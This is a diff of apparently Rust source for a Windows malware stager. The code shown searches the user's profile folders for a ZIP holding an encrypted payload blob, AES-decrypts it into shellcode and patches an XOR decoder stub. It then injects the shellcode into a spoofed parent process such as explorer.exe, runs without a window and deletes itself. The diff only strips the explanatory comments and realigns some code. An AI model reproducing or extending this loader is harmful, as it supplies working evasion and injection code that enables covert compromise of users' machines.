@@ -12,8 +12,6 @@ use std::os::windows::process::CommandExt;
 type Aes256CbcDec = cbc::Decryptor<Aes256>;
 const CREATE_NO_WINDOW: u32 = 0x0800_0000;
 
-/// Decode a THORNLDR blob that contains a per-build XOR decoder stub.
-/// See direct_exec/main.rs for full explanation.
 fn decode_blob(encrypted: &[u8]) -> Vec<u8> {
     if encrypted.len() < 56 || encrypted[0] != 0xEB || encrypted[1] != 0x0E {
         return encrypted.to_vec();
@@ -29,7 +27,6 @@ fn decode_blob(encrypted: &[u8]) -> Vec<u8> {
             *b ^= xor_key;
         }
     }
-    // Patch JMP: EB 0E (→ decoder) → EB 36 (→ stub at offset 56 directly).
     blob[1] = 0x36;
     blob
 }
@@ -45,14 +42,12 @@ fn self_delete() {
 }
 
 fn main() {
-    // Find the PPID spoof target (e.g. explorer.exe)
     let ppid_name = unsafe { config::STAGER_CONFIG.ppid_proc() }.to_owned();
     let parent_pid = match ppid_spoof::find_pid(&ppid_name) {
         Some(pid) => pid,
-        None => return,
+        None      => return,
     };
 
-    // Search common user directories for a ZIP containing the THORNPLD blob
     let mut search_dirs: Vec<std::path::PathBuf> = Vec::new();
     if let Ok(profile) = std::env::var("USERPROFILE") {
         let base = std::path::PathBuf::from(&profile);
@@ -83,18 +78,18 @@ fn main() {
         })
     {
         Some(pair) => pair,
-        None => return,
+        None       => return,
     };
 
-    let len = u32::from_le_bytes(zip_bytes[pos+8..pos+12].try_into().unwrap_or([0;4])) as usize;
+    let len       = u32::from_le_bytes(zip_bytes[pos+8..pos+12].try_into().unwrap_or([0;4])) as usize;
     let encrypted = &zip_bytes[pos+12..pos+12+len];
     let (key, iv) = unsafe { (config::STAGER_CONFIG.key(), config::STAGER_CONFIG.iv()) };
     let mut dec_buf = encrypted.to_vec();
     let shellcode = match Aes256CbcDec::new(key.into(), iv.into())
         .decrypt_padded_mut::<Pkcs7>(&mut dec_buf)
     {
-        Ok(sc)  => decode_blob(sc),
-        Err(_)  => return,
+        Ok(sc) => decode_blob(sc),
+        Err(_) => return,
     };
 
     if injection::inject(parent_pid, &shellcode).is_err() {
